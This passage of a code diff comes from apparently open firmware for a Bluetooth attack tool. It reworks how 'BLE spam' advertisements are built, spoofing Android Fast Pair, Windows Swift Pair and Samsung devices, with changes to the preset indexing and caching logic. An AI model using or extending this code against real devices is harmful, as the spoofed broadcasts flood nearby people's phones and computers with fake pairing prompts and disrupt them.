-                int ouiCount = sizeof(SAMSUNG_MAC_OUIS) / sizeof(SAMSUNG_MAC_OUIS[0]);
-                char macBuf[18];
-                snprintf(
-                    macBuf, sizeof(macBuf), "%s:%02X:%02X:%02X", SAMSUNG_MAC_OUIS[random(ouiCount)],
-                    (unsigned)random(256), (unsigned)random(256), (unsigned)random(256)
-                );
-                useSamsung = (random(2) == 0) && isSamsungDevice(String(macBuf));
-            }
-            advertisementData = GetUniversalAdvertisementData(useSamsung ? Samsung : Google);
-            // Samsung branch already sets its own flags (or intentionally omits
-            // them for the 31-byte Galaxy Buds packet, which has no room left).
-            if (!useSamsung) advertisementData.setFlags(0x06);
-            return true;
-        }
+        case BLE_SPAM_ATTACK_ANDROID_ALERT:
+            // Device index = brand profile (ANDROID_BRAND_*). Each brand sends
+            // its own Fast Pair models + vendor payloads (Samsung/Xiaomi/vivo).
+            return bleSpamBuildAndroidBrand(deviceIndex, advertisementData);
         case BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR: {
+            int nVersions = BLE_SPAM_WINDOWS_VERSION_COUNT;
             int nPresets = (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0]));
-            String name;
-            if (deviceIndex == nPresets) {
-                // Random / All: fresh random preset every packet
-                name = String(BLE_SPAM_WINDOWS_PRESETS[random(nPresets)]);
-            } else if (deviceIndex >= 0 && deviceIndex < nPresets) {
-                name = String(BLE_SPAM_WINDOWS_PRESETS[deviceIndex]);
-            } else {
-                // custom saved name
-                name = bleSpamSwiftPairName.length() > 0 ? bleSpamSwiftPairName
-                                                         : String(BLE_SPAM_WINDOWS_PRESETS[0]);
+            int randomIdx = nVersions;
+            int presetBase = nVersions + 1;
+            int savedBase = presetBase + nPresets;
+            std::vector<String> saved = bleSpamLoadCustomNames("bs_sp");
+            int addNewIdx = savedBase + (int)saved.size();
+            if (deviceIndex == randomIdx) {
+                // Random / All: mix every Windows version and fun preset
+                int pick = random(nVersions + nPresets);
+                if (pick < nVersions) return bleSpamBuildWindowsVersion(pick, advertisementData);
+                return bleSpamBuildWindowsSwiftPair(BLE_SPAM_WINDOWS_PRESETS[pick - nVersions], advertisementData);
             }
-            advertisementData = GetUniversalAdvertisementData(Microsoft, name);
-            advertisementData.setFlags(0x06);
-            return true;
+            if (deviceIndex >= 0 && deviceIndex < nVersions)
+                return bleSpamBuildWindowsVersion(deviceIndex, advertisementData);
+            if (deviceIndex >= presetBase && deviceIndex < savedBase)
+                return bleSpamBuildWindowsSwiftPair(
+                    BLE_SPAM_WINDOWS_PRESETS[deviceIndex - presetBase], advertisementData
+                );
+            if (deviceIndex >= savedBase && deviceIndex < addNewIdx)
+                return bleSpamBuildWindowsSwiftPair(
+                    bleSpamSwiftPairName.length() > 0 ? bleSpamSwiftPairName.c_str()
+                                                      : BLE_SPAM_WINDOWS_PRESETS[0],
+                    advertisementData
+                );
+            return bleSpamBuildWindowsSwiftPair(BLE_SPAM_WINDOWS_PRESETS[0], advertisementData);
         }
         case BLE_SPAM_ATTACK_SAMSUNG: {
             // Device list: 0=Galaxy Buds, 1=Galaxy Watch, 2=Generic Samsung, 3=Random / All
@@ -1611,8 +2088,12 @@ static bool bleSpamBuildAdvertisementData(
 
 static bool bleSpamIsCacheable(BleSpamAttackType attackType, int deviceIndex) {
     if (attackType == BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR) {
+        // Versions rotate a random name every packet; Random / All mixes
+        // everything. Only the fixed fun presets and saved custom names can be cached.
+        int nVersions = BLE_SPAM_WINDOWS_VERSION_COUNT;
         int nPresets = (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0]));
-        return deviceIndex != nPresets; // Random / All: new random preset every packet
+        int presetBase = nVersions + 1;
+        return deviceIndex >= presetBase && deviceIndex < presetBase + nPresets;
     }
     if (attackType == BLE_SPAM_ATTACK_BLE_BEACON) {
         int nPresets = (int)(sizeof(BLE_SPAM_BEACON_PRESETS) / sizeof(BLE_SPAM_BEACON_PRESETS[0]));
@@ -2382,7 +2863,9 @@ static bool bleSpamHandleCustomNameDevice(
     int nPresets = (type == BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR)
                        ? (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0]))
                        : (int)(sizeof(BLE_SPAM_BEACON_PRESETS) / sizeof(BLE_SPAM_BEACON_PRESETS[0]));
-    int savedBase = nPresets + 1; // nPresets is the "Random / All" entry
+    int savedBase = (type == BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR)
+                        ? BLE_SPAM_WINDOWS_VERSION_COUNT + 1 + nPresets
+                        : nPresets + 1; // nPresets is the "Random / All" entry
 
     std::vector<String> saved = bleSpamLoadCustomNames(ns);
     int addNewIdx = savedBase + (int)saved.size();
